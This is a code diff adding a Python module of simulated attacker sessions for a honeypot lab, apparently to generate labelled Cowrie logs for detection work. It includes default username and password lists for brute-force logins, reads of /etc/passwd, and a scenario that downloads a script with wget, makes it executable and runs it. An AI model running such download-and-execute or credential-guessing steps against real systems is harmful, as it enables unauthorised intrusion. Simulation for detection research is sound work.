@@ -1,0 +1,121 @@
+"""Transport-independent attack scenarios (pure data, no I/O).
+
+A scenario turns an RNG into a ``SessionPlan``: the login attempts and the shell
+actions (with think-time) one lab attacker performs. The same plan can be rendered
+as Cowrie JSONL (dry-run) or replayed over real SSH by a transport.
+"""
+
+from __future__ import annotations
+
+import random
+from dataclasses import dataclass, field
+from typing import Callable
+
+from src.common.taxonomy import label_to_id
+
+DUMMY_PAYLOAD_URL = "http://192.168.56.1:8000/dummy.sh"  # lab-internal inert file, never real malware
+
+
+@dataclass(frozen=True)
+class LoginAttempt:
+    username: str
+    password: str
+    success: bool
+    delay: float  # seconds since previous step
+
+
+@dataclass(frozen=True)
+class ShellStep:
+    command: str
+    delay: float  # think-time before typing the command
+    failed: bool = False
+    download_url: str | None = None  # emits a file_download event after the command
+    download_sha: str | None = None
+
+
+@dataclass
+class SessionPlan:
+    scenario: str
+    label: str
+    logins: list[LoginAttempt] = field(default_factory=list)
+    steps: list[ShellStep] = field(default_factory=list)
+
+    @property
+    def label_id(self) -> int:
+        return label_to_id(self.label)
+
+
+_USERS = ["root", "admin", "ubuntu", "pi", "user", "test"]
+_PASSWORDS = ["123456", "password", "admin", "root", "toor", "1234", "letmein", "qwerty"]
+
+
+def _hex(rng: random.Random, n: int = 64) -> str:
+    return "".join(rng.choice("0123456789abcdef") for _ in range(n))
+
+
+def recon_scan(rng: random.Random) -> SessionPlan:
+    """Quick banner/port check: login then at most 2 fast commands."""
+    plan = SessionPlan("recon_scan", "recon_scan")
+    plan.logins.append(LoginAttempt("root", rng.choice(_PASSWORDS), True, round(rng.uniform(0.2, 1.0), 3)))
+    for cmd in rng.sample(["uname -a", "cat /proc/cpuinfo", "uname -m", "whoami"], k=rng.randint(1, 2)):
+        plan.steps.append(ShellStep(cmd, round(rng.uniform(0.1, 0.6), 3)))
+    return plan
+
+
+def brute_force(rng: random.Random) -> SessionPlan:
+    """Credential stuffing: >=3 failed logins, never gets a shell."""
+    plan = SessionPlan("brute_force", "brute_force")
+    for _ in range(rng.randint(4, 9)):
+        plan.logins.append(
+            LoginAttempt(rng.choice(_USERS), rng.choice(_PASSWORDS) + str(rng.randint(0, 99)), False,
+                         round(rng.uniform(0.3, 1.2), 3))
+        )
+    return plan
+
+
+def malware_download(rng: random.Random) -> SessionPlan:
+    """Fetches and runs an inert dummy payload from the lab's own host."""
+    plan = SessionPlan("malware_download", "malware_delivery")
+    plan.logins.append(LoginAttempt("root", rng.choice(_PASSWORDS), True, round(rng.uniform(0.3, 1.0), 3)))
+    plan.steps += [
+        ShellStep("cd /tmp", round(rng.uniform(0.2, 0.8), 3)),
+        ShellStep(f"wget {DUMMY_PAYLOAD_URL}", round(rng.uniform(0.2, 0.8), 3),
+                  download_url=DUMMY_PAYLOAD_URL, download_sha=_hex(rng)),
+        ShellStep("chmod +x dummy.sh", round(rng.uniform(0.2, 0.8), 3)),
+        ShellStep("./dummy.sh", round(rng.uniform(0.2, 0.8), 3)),
+    ]
+    return plan
+
+
+def bot_script(rng: random.Random) -> SessionPlan:
+    """Scripted post-login commands at near-constant cadence, no download."""
+    plan = SessionPlan("bot_script", "automated_bot")
+    plan.logins.append(LoginAttempt("root", rng.choice(_PASSWORDS), True, round(rng.uniform(0.2, 0.6), 3)))
+    cmds = ["uname -a", "cat /proc/cpuinfo", "free -m", "ls -la /", "ps aux", "crontab -l"]
+    cadence = rng.uniform(0.1, 0.35)
+    for cmd in cmds[: rng.randint(4, len(cmds))]:
+        plan.steps.append(ShellStep(cmd, round(cadence + rng.uniform(0.0, 0.05), 3)))
+    return plan
+
+
+def human_typing(rng: random.Random) -> SessionPlan:
+    """Manual exploration: irregular pauses, navigation commands, an occasional typo."""
+    plan = SessionPlan("human_typing", "human_interactive")
+    plan.logins.append(LoginAttempt("admin", rng.choice(_PASSWORDS), True, round(rng.uniform(1.5, 4.0), 3)))
+    pool = ["ls -la", "cd /etc", "cat /etc/passwd", "pwd", "whoami", "cd /var/log", "ls", "ps aux", "history"]
+    cmds = rng.sample(pool, k=rng.randint(5, 8))
+    if rng.random() < 0.7:
+        cmds.insert(rng.randint(1, len(cmds) - 1), "ls -lz")  # typo -> command failed
+    for cmd in cmds:
+        plan.steps.append(ShellStep(cmd, round(rng.uniform(0.8, 9.5), 3), failed=(cmd == "ls -lz")))
+    plan.steps.append(ShellStep("exit", round(rng.uniform(0.8, 3.0), 3)))
+    return plan
+
+
+SCENARIOS: dict[str, Callable[[random.Random], SessionPlan]] = {
+    "recon_scan": recon_scan,
+    "brute_force": brute_force,
+    "malware_download": malware_download,
+    "bot_script": bot_script,
+    "human_typing": human_typing,
+}
